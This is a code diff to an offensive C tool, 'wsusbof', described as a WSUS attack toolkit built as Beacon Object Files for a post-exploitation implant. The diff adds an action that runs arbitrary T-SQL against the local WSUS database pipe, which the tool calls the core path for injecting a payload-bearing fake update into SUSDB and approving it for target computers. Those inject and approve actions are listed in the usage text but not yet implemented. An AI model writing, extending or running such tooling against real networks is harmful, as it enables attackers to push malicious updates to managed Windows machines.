@@ -1,12 +1,11 @@
 /*
  * wsusbof — WSUS attack toolkit as Beacon Object Files.
  *
- * Clean-room implementation: TDS from the [MS-TDS] open specification,
- * SUSDB interaction re-derived from schema introspection. See docs/DESIGN.md.
- *
  * Actions:
  *   locate                      - dump this host's WSUS server + WU client config
- *   create / approve / check / delete - SUSDB injection (TDS stack, in progress)
+ *   test                        - TDS handshake probe against the local WID pipe
+ *   query                       - arbitrary T-SQL against the local WID pipe
+ *   create / approve / check / delete - SUSDB injection (step 2)
  */
 
 #include <windows.h>
@@ -55,6 +54,7 @@ static void usage(void)
     BeaconPrintf(CALLBACK_OUTPUT, "wsusbof — WSUS attack toolkit (BOF)");
     BeaconPrintf(CALLBACK_OUTPUT, "  wsusbof locate                                 : dump WSUS server + WU client config of this host");
     BeaconPrintf(CALLBACK_OUTPUT, "  wsusbof test [pipe] [db]                       : TDS handshake + SELECT @@VERSION over the WID pipe");
+    BeaconPrintf(CALLBACK_OUTPUT, "  wsusbof query [pipe] [db] \"<sql>\"             : run arbitrary T-SQL against the WID pipe");
     BeaconPrintf(CALLBACK_OUTPUT, "  wsusbof create <title> <author> <kb> <payload>  : inject update into SUSDB   [TDS, in progress]");
     BeaconPrintf(CALLBACK_OUTPUT, "  wsusbof approve <updateid> <computer>         : approve update for target   [TDS, in progress]");
     BeaconPrintf(CALLBACK_OUTPUT, "  wsusbof check                                  : list injected updates       [TDS, in progress]");
@@ -255,7 +255,7 @@ static void action_test(datap *parser)
     sql = a2u_alloc("SELECT @@VERSION");
     if (!sql) { BeaconPrintf(CALLBACK_ERROR, "[!] oom"); tds_close(c); return; }
 
-    rc = tds_sqlbatch(c, sql, &r);
+    rc = tds_sqlbatch(c, sql, &r, NULL);
     xfree(sql);
     if (r) {
         print_result_messages(r);
@@ -270,6 +270,63 @@ static void action_test(datap *parser)
         return;
     }
     BeaconPrintf(CALLBACK_OUTPUT, "[+] batch OK — TDS stack verified against live WID");
+    tds_close(c);
+}
+
+/* ---------------- query (arbitrary T-SQL) ----------------
+ * wsusbof query [pipe] [db] "<sql>"
+ * Runs any T-SQL batch against the local WID and streams rows. This is
+ * the core capability: step-two SUSDB work (schema introspection and the
+ * injection sequences) runs through this path.
+ */
+static void row_printer(tds_result *r, unsigned int ncols)
+{
+    unsigned int i;
+    BeaconPrintf(CALLBACK_OUTPUT, "  > ");
+    for (i = 0; i < ncols && i < 16; i++)
+        BeaconPrintf(CALLBACK_OUTPUT, "%s%s", r->cells[i] ? r->cells[i] : "NULL",
+                     (i + 1 < ncols && i + 1 < 16) ? " | " : "");
+}
+
+static void action_query(datap *parser)
+{
+    char *pipe = BeaconDataExtract(parser, NULL);
+    char *db   = BeaconDataExtract(parser, NULL);
+    char *sql  = BeaconDataExtract(parser, NULL);
+    tds_conn *c = NULL;
+    tds_result *r = NULL;
+    unsigned short *wsql = NULL;
+    int rc;
+
+    if (!sql || !*sql) {
+        BeaconPrintf(CALLBACK_ERROR, "[!] usage: wsusbof query [pipe] [db] \"<sql>\"");
+        return;
+    }
+    if (!pipe || !*pipe) pipe = "\\\\.\\pipe\\MICROSOFT##WID\\tsql\\query";
+    if (!db || !*db)     db   = "SUSDB";
+
+    BeaconPrintf(CALLBACK_OUTPUT, "[*] wsusbof query: db=%s sql=%s", db, sql);
+
+    rc = tds_connect_pipe(pipe, db, &c);
+    if (rc != TDS_OK) {
+        BeaconPrintf(CALLBACK_ERROR, "[!] connect/handshake failed (%d): %s", rc, tds_last_error(c));
+        tds_close(c);
+        return;
+    }
+
+    wsql = a2u_alloc(sql);
+    if (!wsql) { BeaconPrintf(CALLBACK_ERROR, "[!] oom"); tds_close(c); return; }
+
+    rc = tds_sqlbatch(c, wsql, &r, row_printer);
+    xfree(wsql);
+    if (r) {
+        print_result_messages(r);
+        if (rc == TDS_OK)
+            BeaconPrintf(CALLBACK_OUTPUT, "[+] %lu row(s)", r->row_count);
+        tds_result_free(r);
+    }
+    if (rc != TDS_OK && rc != TDS_ERR_SQLERROR)
+        BeaconPrintf(CALLBACK_ERROR, "[!] batch failed (%d): %s", rc, tds_last_error(c));
     tds_close(c);
 }
 
@@ -303,11 +360,13 @@ void go(char *args, int alen)
         action_locate();
     } else if (xstreq(action, "test")) {
         action_test(&parser);
+    } else if (xstreq(action, "query")) {
+        action_query(&parser);
     } else if (xstreq(action, "create") ||
                xstreq(action, "approve") ||
                xstreq(action, "check") ||
                xstreq(action, "delete")) {
-        BeaconPrintf(CALLBACK_ERROR, "[!] action '%s' pending the TDS stack (see docs/DESIGN.md)", action);
+        BeaconPrintf(CALLBACK_ERROR, "[!] action '%s' not implemented yet", action);
     } else {
         BeaconPrintf(CALLBACK_ERROR, "[!] unknown action: %s", action);
         usage();
